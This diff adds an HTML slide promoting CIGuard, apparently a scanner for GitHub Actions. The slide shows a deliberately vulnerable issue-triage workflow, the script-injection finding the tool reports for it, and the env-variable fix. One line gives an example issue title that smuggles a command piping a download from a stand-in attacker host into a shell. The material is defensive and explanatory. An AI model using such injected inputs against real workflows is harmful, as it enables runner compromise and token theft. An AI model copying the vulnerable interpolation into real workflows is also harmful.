@@ -1,0 +1,92 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>CIGuard: what it catches</title>
+<link rel="stylesheet" href="base.css">
+<style>
+  body { width: 1200px; height: 720px; }
+  header { position: absolute; left: 56px; top: 44px; right: 56px; }
+  header h2 { margin-top: 10px; }
+  .col { position: absolute; top: 172px; height: 470px; }
+  .left { left: 56px; width: 580px; }
+  .right { left: 684px; width: 460px; }
+  .label { font-size: 14px; font-weight: 700; letter-spacing: 0.14em; text-transform: uppercase; color: var(--fg-dim); margin-bottom: 10px; }
+
+  .file { height: 442px; overflow: hidden; }
+  .file .tab {
+    height: 40px; padding: 0 18px; display: flex; align-items: center;
+    border-bottom: 1px solid var(--line); font-family: var(--mono); font-size: 14.5px; color: var(--fg-muted);
+  }
+  .file pre {
+    font-family: var(--mono); font-size: 15px; line-height: 1.62; color: var(--fg-soft);
+    padding: 14px 0 0; counter-reset: ln;
+    font-variant-ligatures: none;
+  }
+  .file pre span.l { display: block; padding: 0 18px 0 0; }
+  .file pre span.l::before {
+    counter-increment: ln; content: counter(ln);
+    display: inline-block; width: 46px; padding-right: 14px; text-align: right; color: var(--fg-dim);
+  }
+  .file pre .hit { background: rgba(239, 68, 68, 0.16); box-shadow: inset 3px 0 0 var(--crit); }
+  .file pre .k { color: #9cc9ff; }
+  .file pre .x { color: #ffb4a8; font-weight: 600; }
+  .why { margin: 14px 18px 0; font-size: 16px; line-height: 1.42; color: var(--fg-muted); }
+  .why code { color: #ffb4a8; font-size: 14px; white-space: nowrap; }
+
+  .finding { height: 442px; padding: 22px 22px; }
+  .finding .top { display: flex; align-items: center; gap: 12px; }
+  .finding .id { font-family: var(--mono); font-size: 15.5px; color: var(--fg-muted); }
+  .finding h3 { font-size: 24px; font-weight: 700; letter-spacing: -0.01em; margin-top: 10px; }
+  .finding .loc { font-family: var(--mono); font-size: 14.5px; color: var(--fg-dim); margin-top: 3px; }
+  .finding p { font-size: 16.5px; color: var(--fg-muted); margin-top: 14px; line-height: 1.42; }
+  .finding .fix-label { margin-top: 20px; font-size: 14px; font-weight: 700; letter-spacing: 0.14em; text-transform: uppercase; color: var(--low); }
+  .finding .code { margin-top: 8px; font-size: 14.5px; line-height: 1.55; padding: 12px 14px; }
+  .grade-row { margin-top: 20px; display: flex; align-items: center; gap: 12px; font-size: 16px; color: var(--fg-muted); }
+  .grade {
+    width: 38px; height: 38px; border-radius: 9px; display: grid; place-items: center;
+    font-weight: 700; font-size: 21px; color: var(--high);
+    background: rgba(249, 115, 22, 0.14); border: 1.5px solid var(--high);
+  }
+  .bridge { position: absolute; left: 639px; top: 406px; width: 42px; height: 30px; }
+</style>
+</head>
+<body>
+  <header>
+    <div class="eyebrow">What it catches</div>
+    <h2>It points to the line <em>an attacker could use.</em></h2>
+  </header>
+
+  <div class="col left">
+    <div class="label">Your workflow</div>
+    <div class="card file">
+      <div class="tab"><span>.github/workflows/issue-triage.yml</span></div>
+<pre><span class="l"><span class="k">name</span>: issue-triage</span><span class="l"><span class="k">on</span>:</span><span class="l">  <span class="k">issues</span>:</span><span class="l">    <span class="k">types</span>: [opened]</span><span class="l"><span class="k">permissions</span>:</span><span class="l">  <span class="k">issues</span>: write</span><span class="l"><span class="k">jobs</span>:</span><span class="l">  <span class="k">greet</span>:</span><span class="l">    <span class="k">runs-on</span>: ubuntu-latest</span><span class="l">    <span class="k">steps</span>:</span><span class="l">      - <span class="k">run</span>: |</span><span class="l hit">          echo "Opened <span class="x">${{ github.event.issue.title }}</span>"</span></pre>
+      <p class="why">Anyone can open an issue. A title such as <code>"; curl attacker.example | sh #</code> becomes part of the script and runs on your runner, within reach of this workflow's token.</p>
+    </div>
+  </div>
+
+  <svg class="bridge" viewBox="0 0 42 30" fill="none" stroke="#58a6ff" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 15h31M26 6l9 9-9 9"/></svg>
+
+  <div class="col right">
+    <div class="label">What it reports</div>
+    <div class="card finding">
+      <div class="top"><span class="sev crit">Critical</span><span class="id">GHA-PIPE-003</span></div>
+      <h3>Script Injection via Untrusted Context</h3>
+      <div class="loc">greet · steps[0].run</div>
+      <p>The value is substituted into the script text before it is parsed, so whoever controls it controls the script.</p>
+      <div class="fix-label">The fix</div>
+<div class="code"><span class="k">env</span>:
+  VALUE: ${{ github.event.issue.title }}
+<span class="k">run</span>: echo "$VALUE"</div>
+      <div class="grade-row"><span class="grade">D</span><span>One Critical finding caps the grade at D.</span></div>
+    </div>
+  </div>
+
+  <div class="footer-note">
+    <div class="lockup small"><svg viewBox="0 0 100 127" aria-hidden="true"><path d="M0 0H100V78.5L50 127L0 78.5Z" fill="#58a6ff"/><path d="M25 52H75" stroke="#0c1018" stroke-width="5.5"/><circle cx="25" cy="52" r="9.2" fill="#0c1018"/><circle cx="50" cy="52" r="9.2" fill="#0c1018"/><circle cx="75" cy="52" r="9.2" fill="#0c1018"/></svg><span class="wordmark">CIGuard</span></div>
+    <span class="note">The finding <code>ciguard scan</code> reports for the workflow shown. Description shortened.</span>
+    <span class="url">pip install ciguard</span>
+  </div>
+</body>
+</html>
